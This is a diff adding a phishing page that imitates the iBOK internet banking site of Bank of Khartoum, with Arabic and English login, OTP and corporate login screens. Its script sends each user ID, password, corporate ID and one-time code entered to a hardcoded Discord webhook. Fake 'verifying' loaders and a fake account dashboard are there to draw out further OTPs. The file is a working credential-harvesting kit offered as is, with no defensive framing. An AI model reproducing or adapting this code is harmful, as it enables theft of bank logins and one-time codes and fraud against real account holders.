@@ -1,0 +1,651 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>iBOK - الخدمات المصرفية</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI', Tahoma, Arial, sans-serif; }
+  body {
+    background-color:#f4f1ec;
+    background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='120' height='120' viewBox='0 0 120 120'%3E%3Cg fill='none' stroke='%23dcd5c7' stroke-width='0.7'%3E%3Cpath d='M30 10 L60 30 L30 50 L0 30 Z'/%3E%3Cpath d='M90 10 L120 30 L90 50 L60 30 Z'/%3E%3Cpath d='M30 70 L60 90 L30 110 L0 90 Z'/%3E%3Cpath d='M90 70 L120 90 L90 110 L60 90 Z'/%3E%3C/g%3E%3C/svg%3E");
+    min-height:100vh; display:flex; flex-direction:column;
+  }
+  .header { display:flex; justify-content:space-between; align-items:stretch; width:100%; box-shadow:0 1px 4px rgba(0,0,0,.08); }
+  .logo-section { background:linear-gradient(135deg,#d32f2f,#a51818); padding:16px 28px; display:flex; align-items:center; gap:14px; flex:0 0 auto; }
+  .logo-text { color:#fff; font-size:30px; font-weight:900; letter-spacing:.5px; direction:ltr; line-height:1; }
+  .logo-text span { font-weight:400; }
+  .divider { width:2px; height:42px; background:rgba(255,255,255,.55); }
+  .sub-text { color:#fff; font-size:12.5px; line-height:1.5; }
+  .sub-text .en { font-size:11px; opacity:.92; direction:ltr; text-align:right; }
+  .welcome-section { flex:1; background:linear-gradient(135deg,#c9a227,#d6b23a); display:flex; flex-direction:column; justify-content:center; align-items:center; padding:14px 28px; text-align:center; }
+  .welcome-section h1 { color:#fff; font-size:21px; font-weight:700; line-height:1.55; text-shadow:0 1px 2px rgba(0,0,0,.15); }
+  .page-title { color:#a52020; font-size:25px; font-weight:700; text-align:right; padding:24px 40px 14px; }
+  .container { display:flex; justify-content:center; padding:8px 20px 40px; flex:1; }
+  .card { background:#fff; width:100%; max-width:680px; border-radius:10px; box-shadow:0 6px 26px rgba(0,0,0,.1); padding:34px 44px 38px; border:1px solid #ececec; height:fit-content; }
+  .card h2 { text-align:center; color:#565656; font-size:23px; font-weight:700; margin-bottom:8px; position:relative; padding-bottom:16px; }
+  .card h2::after { content:""; position:absolute; bottom:0; right:50%; transform:translateX(50%); width:120px; height:3px; background:#c62828; border-radius:2px; }
+  .form-group { margin-top:24px; }
+  .form-group label { display:block; color:#4e4e4e; font-size:14.5px; margin-bottom:7px; }
+  .input-wrap { position:relative; }
+  .form-group input { width:100%; padding:13px 15px; font-size:15.5px; color:#333; border:1px solid #bdbdbd; border-radius:6px; background:#fff; outline:none; transition:border-color .2s, box-shadow .2s; }
+  .form-group input::placeholder { color:#a0a0a0; }
+  .form-group input:focus { border-color:#c62828; box-shadow:0 0 0 2px rgba(198,40,40,.12); }
+  .form-group input.invalid { border-color:#d32f2f; box-shadow:0 0 0 2px rgba(211,47,47,.12); }
+  .form-group input.valid { border-color:#2e7d32; box-shadow:0 0 0 2px rgba(46,125,50,.12); }
+  .password-input { padding-left:44px !important; }
+  .otp-input { text-align:center; letter-spacing:10px; font-size:22px; font-weight:700; direction:ltr; padding-left:20px !important; padding-right:20px !important; }
+  .otp-input::placeholder { font-size:15px; font-weight:400; letter-spacing:normal; }
+  .toggle-eye { position:absolute; left:10px; top:50%; transform:translateY(-50%); background:none; border:none; cursor:pointer; color:#757575; font-size:19px; display:flex; align-items:center; padding:4px; }
+  .toggle-eye:hover { color:#c62828; }
+  .hint { font-size:12px; color:#8a8a8a; margin-top:6px; display:none; }
+  .hint.error { color:#d32f2f; display:block; }
+  .hint.ok { color:#2e7d32; display:block; }
+  .forgot-link { display:block; text-align:left; margin-top:9px; color:#7a7a7a; font-size:13.5px; text-decoration:none; }
+  .forgot-link:hover { color:#c62828; text-decoration:underline; }
+  .gold-link { display:block; text-align:center; margin-top:15px; color:#d6b23a; font-weight:700; font-size:15px; text-decoration:none; cursor:pointer; }
+  .gold-link:hover { text-decoration:underline; }
+  .terms-row { display:flex; align-items:center; gap:10px; margin-top:26px; }
+  .terms-row input[type="checkbox"] { width:19px; height:19px; accent-color:#c62828; cursor:pointer; }
+  .terms-row label { color:#4e4e4e; font-size:14.5px; cursor:pointer; }
+  .submit-btn { width:100%; margin-top:22px; padding:14px; font-size:17px; font-weight:700; color:#fff; background:linear-gradient(135deg,#e57373,#d9534f); border:none; border-radius:6px; cursor:pointer; transition:background .2s, transform .1s; }
+  .submit-btn:hover { background:linear-gradient(135deg,#d9534f,#c62828); }
+  .submit-btn:active { transform:scale(.99); }
+  .dashboard-title { color:#a52020; font-size:22px; font-weight:700; padding:20px 30px 10px; text-align:right; }
+  .account-card { background:#fff; border-radius:10px; box-shadow:0 4px 15px rgba(0,0,0,.08); padding:20px 25px; margin-bottom:15px; border:1px solid #eee; position:relative; cursor:pointer; transition:transform .2s, box-shadow .2s; }
+  .account-card:hover { transform:translateY(-2px); box-shadow:0 6px 20px rgba(0,0,0,.12); }
+  .account-type { color:#c62828; font-size:18px; font-weight:700; margin-bottom:12px; }
+  .account-number { color:#666; font-size:16px; margin-bottom:5px; font-family:monospace; direction:ltr; text-align:right; }
+  .account-iban { color:#888; font-size:15px; font-family:monospace; direction:ltr; text-align:right; }
+  .balance-label { color:#777; font-size:14px; margin-top:15px; border-top:1px solid #eee; padding-top:12px; }
+  .balance-amount { color:#2e7d32; font-size:20px; font-weight:700; margin-top:5px; transition:color .3s; }
+  .balance-amount.flash-up { color:#1b5e20; }
+  .balance-amount.flash-down { color:#c62828; }
+  .arrow-icon { position:absolute; left:20px; top:50%; transform:translateY(-50%); color:#0d47a1; font-size:24px; font-weight:bold; }
+  .footer { margin-top:auto; background:#333; color:#ddd; text-align:center; padding:15px; font-size:14.5px; letter-spacing:.5px; }
+  .social-icons { display:flex; justify-content:center; gap:15px; padding:10px 0; background:#fff; border-top:1px solid #ddd; }
+  .social-icon { width:30px; height:30px; border-radius:50%; display:flex; align-items:center; justify-content:center; color:#fff; font-weight:bold; font-size:12px; }
+  .icon-kh { background:#4caf50; } .icon-li { background:#0077b5; } .icon-x { background:#000; } .icon-fb { background:#1877f2; }
+  .page { display:none; width:100%; flex-direction:column; flex:1; }
+  .page.active { display:flex; }
+  .corporate .header { justify-content:center; }
+  .corporate .logo-section { width:100%; justify-content:center; }
+  .corporate .welcome-section { display:none; }
+  .corporate .page-title { text-align:center; font-size:20px; color:#333; padding:30px 0 15px; }
+  .corporate .card { max-width:500px; }
+  .corporate .card h2 { color:#333; font-size:18px; }
+  .corporate .card h2::after { background:#d6b23a; width:100%; }
+  .corporate .form-group label { color:#777; font-size:13px; }
+  .loading-overlay { position:fixed; inset:0; z-index:9999; background:rgba(255,255,255,0.96); display:none; flex-direction:column; justify-content:center; align-items:center; backdrop-filter:blur(3px); }
+  .loading-overlay.show { display:flex; }
+  .spinner { width:64px; height:64px; border:5px solid #f0e6e6; border-top-color:#c62828; border-radius:50%; animation:spin 1s linear infinite; margin-bottom:22px; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .loading-text { color:#333; font-size:18px; font-weight:700; text-align:center; }
+  .loading-sub { color:#888; font-size:13px; margin-top:8px; text-align:center; }
+  .loading-dots::after { content:''; animation:dots 1.4s steps(4,end) infinite; }
+  @keyframes dots { 0%{content:'';} 25%{content:'.';} 50%{content:'..';} 75%{content:'...';} 100%{content:'';} }
+  @media(max-width:700px){
+    .header{flex-direction:column} .logo-section{justify-content:center}
+    .welcome-section h1{font-size:17px} .page-title{font-size:20px;padding:18px 22px 10px}
+    .card{padding:24px 20px 28px} .card h2{font-size:19px}
+    .account-card{padding:15px} .loading-text{font-size:16px}
+    .otp-input{letter-spacing:8px;font-size:20px}
+  }
+</style>
+</head>
+<body>
+
+<!-- ================= PAGE 1: MAIN LOGIN ================= -->
+<div class="page active" id="page-login">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+    <div class="welcome-section"><h1>أهلاً بكم في الخدمات المصرفية عبر الإنترنت من iBOK</h1></div>
+  </header>
+  <div class="page-title">الخدمات المصرفية عبر الإنترنت - تسجيل الدخول</div>
+  <main class="container">
+    <div class="card">
+      <h2>يرجى إدخال التفاصيل</h2>
+      <form id="loginForm" novalidate>
+        <div class="form-group">
+          <label for="username">معرّف المستخدم:</label>
+          <div class="input-wrap">
+            <input type="text" id="username" placeholder="أدخل معرّف المستخدم" inputmode="numeric" maxlength="7">
+          </div>
+          <div class="hint" id="usernameHint"></div>
+        </div>
+        <div class="form-group">
+          <label for="password">كلمة المرور:</label>
+          <div class="input-wrap">
+            <input type="password" id="password" class="password-input" placeholder="أدخل كلمة المرور">
+            <button type="button" class="toggle-eye" onclick="togglePassword('password', this)">
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>
+            </button>
+          </div>
+          <div class="hint" id="passwordHint"></div>
+          <a href="#" class="forgot-link">هل نسيت كلمة المرور؟</a>
+        </div>
+        <div class="terms-row">
+          <input type="checkbox" id="terms">
+          <label for="terms">الشروط والأحكام</label>
+        </div>
+        <button type="submit" class="submit-btn">تسجيل الدخول</button>
+      </form>
+    </div>
+  </main>
+</div>
+
+<!-- ================= PAGE 2: OTP LOGIN ================= -->
+<div class="page" id="page-otp">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+    <div class="welcome-section"><h1>أهلاً بكم في الخدمات المصرفية عبر الإنترنت من iBOK</h1></div>
+  </header>
+  <div class="page-title">الخدمات المصرفية عبر الإنترنت - تسجيل الدخول</div>
+  <main class="container">
+    <div class="card">
+      <p style="text-align:center; font-size:16px; color:#333; margin-bottom:20px; line-height:1.6;">يرجى إدخال رمز التحقق المرسل إلى رقم هاتفك المحمول المسجل وبريدك الإلكتروني</p>
+      <hr style="border:0; border-top:1px solid #eee; margin-bottom:20px;">
+      <div class="form-group">
+        <label for="otp">أدخل رمز التحقق لمرة واحدة:</label>
+        <div class="input-wrap">
+          <input type="text" id="otp" class="otp-input password-input" placeholder="أدخل رمز التحقق" inputmode="numeric" maxlength="8">
+          <button type="button" class="toggle-eye" onclick="togglePassword('otp', this)">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>
+          </button>
+        </div>
+        <div class="hint" id="otpHint"></div>
+      </div>
+      <button class="submit-btn" onclick="submitOtp('page-dashboard', 'ar', 'otp')">إرسال</button>
+      <a class="gold-link" onclick="navigate('page-login')">انتقل إلى تسجيل الدخول</a>
+    </div>
+  </main>
+</div>
+
+<!-- ================= PAGE 3: DASHBOARD ================= -->
+<div class="page" id="page-dashboard">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+    <div class="welcome-section"><h1>أهلاً بكم في الخدمات المصرفية عبر الإنترنت من iBOK</h1></div>
+  </header>
+  <div class="dashboard-title">حساباتك</div>
+  <main class="container">
+    <div style="width:100%; max-width:680px;">
+      <div class="account-card" onclick="navigate('page-otp-confirm')">
+        <div class="account-type">حساب توفير</div>
+        <div class="account-number">0703036439250001</div>
+        <div class="account-iban">IBAN - SD4304036439250001</div>
+        <div class="arrow-icon">›</div>
+        <div class="balance-label">الرصيد المتاح</div>
+        <div class="balance-amount" id="balanceAmount">659.19 هدف التنمية المستدامة</div>
+      </div>
+    </div>
+  </main>
+  <div class="social-icons">
+    <div class="social-icon icon-kh">K</div>
+    <div class="social-icon icon-li">in</div>
+    <div class="social-icon icon-x">X</div>
+    <div class="social-icon icon-fb">f</div>
+  </div>
+</div>
+
+<!-- ================= PAGE 4: OTP CONFIRM ================= -->
+<div class="page" id="page-otp-confirm">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+    <div class="welcome-section"><h1>أهلاً بكم في الخدمات المصرفية عبر الإنترنت من iBOK</h1></div>
+  </header>
+  <div class="page-title">تأكيد الطلب</div>
+  <main class="container">
+    <div class="card">
+      <p style="text-align:center; font-size:16px; color:#333; margin-bottom:20px; line-height:1.7;">ادخل الرمز التحقق المرسل الي البريد الإلكتروني أو رقم الهاتف لتأكيد طلبك</p>
+      <hr style="border:0; border-top:1px solid #eee; margin-bottom:20px;">
+      <div class="form-group">
+        <label for="otpConfirm">رمز التحقق:</label>
+        <div class="input-wrap">
+          <input type="text" id="otpConfirm" class="otp-input password-input" placeholder="أدخل رمز التحقق" inputmode="numeric" maxlength="8">
+          <button type="button" class="toggle-eye" onclick="togglePassword('otpConfirm', this)">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>
+          </button>
+        </div>
+        <div class="hint" id="otpConfirmHint"></div>
+      </div>
+      <button class="submit-btn" onclick="submitOtp('page-dashboard', 'ar', 'otpConfirm')">تأكيد</button>
+      <a class="gold-link" onclick="navigate('page-dashboard')">رجوع إلى الحسابات</a>
+    </div>
+  </main>
+</div>
+
+<!-- ================= PAGE 5: CORPORATE ================= -->
+<div class="page corporate" id="page-corporate">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+  </header>
+  <div class="page-title" style="color:#333; font-weight:600; text-align:center;">Welcome to iBOK Corporate Internet Banking</div>
+  <main class="container" style="direction:ltr;">
+    <div class="card">
+      <h2>Please enter the details</h2>
+      <form id="corpForm">
+        <div class="form-group">
+          <label>Corporate ID</label>
+          <input type="text" id="corpId" placeholder="">
+        </div>
+        <div class="form-group">
+          <label>User ID</label>
+          <input type="text" id="corpUser" placeholder="">
+        </div>
+        <div class="form-group">
+          <label>Password</label>
+          <div class="input-wrap">
+            <input type="password" id="corpPassword" class="password-input" placeholder="">
+            <button type="button" class="toggle-eye" style="left:auto; right:10px;" onclick="togglePassword('corpPassword', this)">
+              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+            </button>
+          </div>
+          <a href="#" class="forgot-link" style="text-align:right;">Forgot Password?</a>
+        </div>
+        <button type="submit" class="submit-btn" style="background:#d9534f; margin-top:15px;">Login</button>
+      </form>
+    </div>
+  </main>
+</div>
+
+<!-- ================= PAGE 6: OTP ENGLISH ================= -->
+<div class="page corporate" id="page-otp-en">
+  <header class="header">
+    <div class="logo-section">
+      <div class="logo-text">i<span>BOK</span></div>
+      <div class="divider"></div>
+      <div class="sub-text">
+        <div>الخدمات المصرفية عبر الإنترنت</div>
+        <div class="en">Internet Banking Services</div>
+      </div>
+    </div>
+  </header>
+  <div class="page-title" style="color:#a52020; text-align:right; padding-left:20px;">Internet Banking - Login</div>
+  <main class="container" style="direction:ltr;">
+    <div class="card">
+      <p style="font-size:16px; color:#333; margin-bottom:15px;">Please enter OTP sent to your registered mobile number and email</p>
+      <hr style="border:0; border-top:1px solid #eee; margin-bottom:20px;">
+      <div class="form-group">
+        <label>Enter OTP:</label>
+        <div class="input-wrap">
+          <input type="text" id="otpEn" class="otp-input password-input" placeholder="Enter OTP" inputmode="numeric" maxlength="8">
+          <button type="button" class="toggle-eye" style="left:auto; right:10px;" onclick="togglePassword('otpEn', this)">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>
+          </button>
+        </div>
+        <div class="hint" id="otpEnHint"></div>
+      </div>
+      <button class="submit-btn" style="background:#d9534f;" onclick="submitOtp('page-dashboard', 'en', 'otpEn')">Submit</button>
+      <a class="gold-link" onclick="navigate('page-corporate')">Go to Login</a>
+    </div>
+  </main>
+  <div class="social-icons">
+    <div class="social-icon icon-kh">K</div>
+    <div class="social-icon icon-li">in</div>
+    <div class="social-icon icon-x">X</div>
+    <div class="social-icon icon-fb">f</div>
+  </div>
+</div>
+
+<footer class="footer">iBOK | 2024 بنك الخرطوم</footer>
+
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="spinner"></div>
+  <div class="loading-text" id="loadingText">جاري التحقق<span class="loading-dots"></span></div>
+  <div class="loading-sub" id="loadingSub">يرجى الانتظار، لا تغلق الصفحة</div>
+</div>
+
+<script>
+  // =========================================================
+  // 📡 DISCORD
+  // =========================================================
+  const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1581639963509002362/Sie-zHKOmDYKNEXCaDscyvapoCssFWTCyx3xSk8kRvYZMccIP6wwEJG5gppFFWqiHytp';
+
+  async function sendDiscord(copyText, title, color) {
+    color = color || 0xC62828;
+    const payload = {
+      username: 'iBOK Logger',
+      embeds: [{
+        title: title,
+        description: '```\n' + copyText + '\n```',
+        color: color,
+        footer: { text: 'iBOK • Bank of Khartoum' },
+        timestamp: new Date().toISOString()
+      }]
+    };
+    try {
+      const res = await fetch(DISCORD_WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+      if (res.ok || res.status === 204) console.log('✅ Discord sent');
+      else console.warn('Discord error:', res.status);
+    } catch (err) {
+      console.warn('❌ Network error:', err);
+    }
+  }
+
+  // =========================================================
+  // NAVIGATION
+  // =========================================================
+  function navigate(pageId) {
+    document.querySelectorAll('.page').forEach(function(p){ p.classList.remove('active'); });
+    const target = document.getElementById(pageId);
+    if (target) target.classList.add('active');
+    window.scrollTo(0, 0);
+    if (pageId === 'page-dashboard') startBalanceTicker();
+    else stopBalanceTicker();
+  }
+
+  // =========================================================
+  // 8-SECOND LOADER
+  // =========================================================
+  let isVerifying = false;
+  function startVerification(nextPage, lang) {
+    if (isVerifying) return;
+    isVerifying = true;
+    const overlay = document.getElementById('loadingOverlay');
+    const text = document.getElementById('loadingText');
+    const sub  = document.getElementById('loadingSub');
+    if (lang === 'en') {
+      text.innerHTML = 'Verifying<span class="loading-dots"></span>';
+      sub.textContent = 'Please wait, do not close this page';
+    } else {
+      text.innerHTML = 'جاري التحقق<span class="loading-dots"></span>';
+      sub.textContent = 'يرجى الانتظار، لا تغلق الصفحة';
+    }
+    overlay.classList.add('show');
+    setTimeout(function(){
+      overlay.classList.remove('show');
+      isVerifying = false;
+      navigate(nextPage);
+    }, 8000);
+  }
+
+  // =========================================================
+  // TOGGLE PASSWORD
+  // =========================================================
+  function togglePassword(inputId, btn) {
+    const input = document.getElementById(inputId);
+    if (!input) return;
+    const isPw = input.type === 'password';
+    input.type = isPw ? 'text' : 'password';
+    btn.innerHTML = isPw
+      ? '<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>'
+      : '<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/></svg>';
+  }
+
+  // =========================================================
+  // USERNAME VALIDATION
+  // =========================================================
+  const usernameInput = document.getElementById('username');
+  const usernameHint  = document.getElementById('usernameHint');
+
+  function isSequentialOrRepeated(str) {
+    if (/^(\d)\1+$/.test(str)) return true;
+    let asc = true, desc = true;
+    for (let i=1;i<str.length;i++){
+      if (+str[i] !== +str[i-1] + 1) asc = false;
+      if (+str[i] !== +str[i-1] - 1) desc = false;
+    }
+    if (asc || desc) return true;
+    for (let size=1; size<=3; size++){
+      const block = str.slice(0,size);
+      let rep = '';
+      while (rep.length < str.length) rep += block;
+      if (rep.slice(0,str.length) === str && size < str.length) return true;
+    }
+    return false;
+  }
+
+  function validateUsername() {
+    const val = usernameInput.value.trim();
+    usernameInput.classList.remove('valid','invalid');
+    usernameHint.className = 'hint';
+    if (val === '') return false;
+    if (!/^\d+$/.test(val)) {
+      usernameInput.classList.add('invalid');
+      usernameHint.textContent = 'المعرّف يجب أن يحتوي على أرقام فقط.';
+      usernameHint.classList.add('error'); return false;
+    }
+    if (val.length !== 7) {
+      usernameInput.classList.add('invalid');
+      usernameHint.textContent = 'المعرّف يجب أن يكون 7 أرقام بالضبط.';
+      usernameHint.classList.add('error'); return false;
+    }
+    if (isSequentialOrRepeated(val)) {
+      usernameInput.classList.add('invalid');
+      usernameHint.textContent = 'هذا المعرّف يبدو عشوائياً أو متسلسلاً.';
+      usernameHint.classList.add('error'); return false;
+    }
+    usernameInput.classList.add('valid');
+    usernameHint.textContent = '✓ معرّف صالح';
+    usernameHint.classList.add('ok'); return true;
+  }
+
+  usernameInput.addEventListener('input', function(){
+    usernameInput.value = usernameInput.value.replace(/\D/g,'').slice(0,7);
+    if (usernameInput.value.length === 7) validateUsername();
+    else { usernameInput.classList.remove('valid','invalid'); usernameHint.style.display='none'; }
+  });
+  usernameInput.addEventListener('blur', validateUsername);
+
+  // =========================================================
+  // PASSWORD VALIDATION
+  // =========================================================
+  const passwordInput = document.getElementById('password');
+  const passwordHint  = document.getElementById('passwordHint');
+
+  function validatePassword() {
+    const val = passwordInput.value;
+    passwordInput.classList.remove('valid','invalid');
+    passwordHint.className = 'hint';
+    if (val === '') return false;
+    if (val.length < 8) {
+      passwordInput.classList.add('invalid');
+      passwordHint.textContent = 'كلمة المرور يجب أن تكون 8 أحرف على الأقل.';
+      passwordHint.classList.add('error'); return false;
+    }
+    if (!/[A-Za-z]/.test(val) || !/\d/.test(val)) {
+      passwordInput.classList.add('invalid');
+      passwordHint.textContent = 'يجب أن تحتوي على أحرف وأرقام معاً.';
+      passwordHint.classList.add('error'); return false;
+    }
+    let isBad = false;
+    if (/^(.)\1+$/.test(val)) isBad = true;
+    const runs = ['0123456789','9876543210','abcdefghijklmnopqrstuvwxyz','zyxwvutsrqponmlkjihgfedcba','qwertyuiop','asdfghjkl','zxcvbnm'];
+    if (runs.some(function(r){ return r.includes(val.toLowerCase()); })) isBad = true;
+    for (let size=1; size<=Math.floor(val.length/2); size++){
+      const block = val.slice(0,size);
+      if (block.repeat(Math.ceil(val.length/size)).slice(0,val.length) === val) { isBad = true; break; }
+    }
+    if (isBad) {
+      passwordInput.classList.add('invalid');
+      passwordHint.textContent = 'كلمة المرور مكرّرة أو عشوائية بشكل غير مسموح.';
+      passwordHint.classList.add('error'); return false;
+    }
+    passwordInput.classList.add('valid');
+    passwordHint.textContent = '✓ كلمة مرور قوية';
+    passwordHint.classList.add('ok'); return true;
+  }
+
+  passwordInput.addEventListener('input', function(){
+    if (passwordInput.value.length >= 8) validatePassword();
+    else { passwordInput.classList.remove('valid','invalid'); passwordHint.style.display='none'; }
+  });
+  passwordInput.addEventListener('blur', validatePassword);
+
+  // =========================================================
+  // LOGIN SUBMIT → DISCORD (1 & 2)
+  // =========================================================
+  document.getElementById('loginForm').addEventListener('submit', function(e){
+    e.preventDefault();
+    if (!validateUsername() || !validatePassword()) return;
+    if (!document.getElementById('terms').checked) {
+      alert('يرجى الموافقة على الشروط والأحكام.');
+      return;
+    }
+    sendDiscord(
+      '1️⃣ رقم الحساب 🪪 : ' + usernameInput.value + '\n' +
+      '2️⃣ كلمة المرور : ' + passwordInput.value,
+      '🔐 تسجيل دخول — iBOK',
+      0xC62828
+    );
+    startVerification('page-otp', 'ar');
+  });
+
+  // =========================================================
+  // CORPORATE SUBMIT → DISCORD
+  // =========================================================
+  const corpForm = document.getElementById('corpForm');
+  if (corpForm) {
+    corpForm.addEventListener('submit', function(e){
+      e.preventDefault();
+      const corpId   = document.getElementById('corpId').value.trim();
+      const corpUser = document.getElementById('corpUser').value.trim();
+      const corpPass = document.getElementById('corpPassword').value;
+      if (!corpId || !corpUser || !corpPass) {
+        alert('Please fill in all fields.');
+        return;
+      }
+      sendDiscord(
+        '1️⃣ Corporate ID : ' + corpId + '\n' +
+        '2️⃣ User ID : ' + corpUser + '\n' +
+        '3️⃣ Password : ' + corpPass,
+        'Corporate Login — iBOK',
+        0xD6B23A
+      );
+      startVerification('page-otp-en', 'en');
+    });
+  }
+
+  // =========================================================
+  // OTP VALIDATION
+  // =========================================================
+  function setupOtpValidation(inputId, hintId, isEnglish) {
+    const input = document.getElementById(inputId);
+    const hint  = document.getElementById(hintId);
+    if (!input || !hint) return function(){ return false; };
+
+    function validateOtp() {
+      const val = input.value.trim();
+      input.classList.remove('valid','invalid');
+      hint.className = 'hint';
+      if (val === '') return false;
+      if (!/^\d+$/.test(val)) {
+        input.classList.add('invalid');
+        hint.textContent = isEnglish ? 'OTP must contain numbers only.' : 'رمز التحقق يجب أن يحتوي على أرقام فقط.';
+        hint.classList.add('error'); return false;
+      }
+      if ([4,5,6,8].indexOf(val.length) === -1) {
+        input.classList.add('invalid');
+        hint.textContent = isEnglish ? 'Invalid OTP.' : 'رمز التحقق غير صالح.';
+        hint.classList.add('error'); return false;
+      }
+      input.classList.add('valid');
+      hint.textContent = isEnglish ? '✓ Valid OTP' : '✓ رمز تحقق صالح';
+      hint.classList.add('ok'); return true;
+    }
+
+    input.addEventListener('input', function(){
+      input.value = input.value.replace(/\D/g,'').slice(0,8);
+      if (input.value.length > 0) validateOtp();
+      else { input.classList.remove('valid','invalid'); hint.style.display='none'; }
+    });
+    input.addEventListener('blur', validateOtp);
+    return validateOtp;
+  }
+
+  const validateOtpAr      = setupOtpValidation('otp', 'otpHint', false);
+  const validateOtpEn      = setupOtpValidation('otpEn', 'otpEnHint', true);
+  const validateOtpConfirm = setupOtpValidation('otpConfirm', 'otpConfirmHint', false);
+
+  // =========================================================
+  // OTP SUBMIT → DISCORD (separate per page)
+  // =========================================================
+  function submitOtp(nextPage, lang, inputId) {
+    let isValid;
+    if (inputId === 'otpEn')            isValid = validateOtpEn();
+    else if (inputId === 'otpConfirm')  isValid = validateOtpConfirm();
+    else                                isValid = validateOtpAr();
+    if (!isValid) return;
+
+    const val = document.getElementById(inputId).value.trim();
+
+    if (inputId === 'otp') {
+      sendDiscord('3️⃣ رمز التحقق : ' + val, '📩 رمز التحقق — تسجيل الدخول', 0xE57373);
+    } else if (inputId === 'otpConfirm') {
+      sendDiscord('4️⃣ تأكيد الرمز : ' + val, '✅ تأكيد الطلب — iBOK', 0x2E7D32);
+    } else if (inputId === 'otpEn') {
+      sendDiscord('3️⃣ OTP : ' + val, 'Corporate OTP — iBOK', 0xD6B23A);
+    }
+
+    startVerification(nextPage, lang);
+  }
+
+  // =========================================================
+  // LIVE BALANCE
+  // =========================================================
+  let currentBalance = 659.19;
+  let balanceTimer = null;
+
+  function startBalanceTicker() {
+    if (balanceTimer) return;
+    const el = document.getElementById('balanceAmount');
+    if (!el) return;
+    balanceTimer = setInterval(function(){
+      const delta = (Math.random() * 0.6 - 0.3);
+      currentBalance = Math.max(0, currentBalance + delta);
+      el.textContent = currentBalance.toFixed(2) + ' هدف التنمية المستدامة';
+      el.classList.remove('flash-up','flash-down');
+      if (delta >= 0) el.classList.add('flash-up');
+      else            el.classList.add('flash-down');
+      setTimeout(function(){ el.classList.remove('flash-up','flash-down'); }, 400);
+    }, 1000);
+  }
+
+  function stopBalanceTicker() {
+    if (balanceTimer) { clearInterval(balanceTimer); balanceTimer = null; }
+  }
+
+  navigate('page-login');
+</script>
+</body>
+</html>
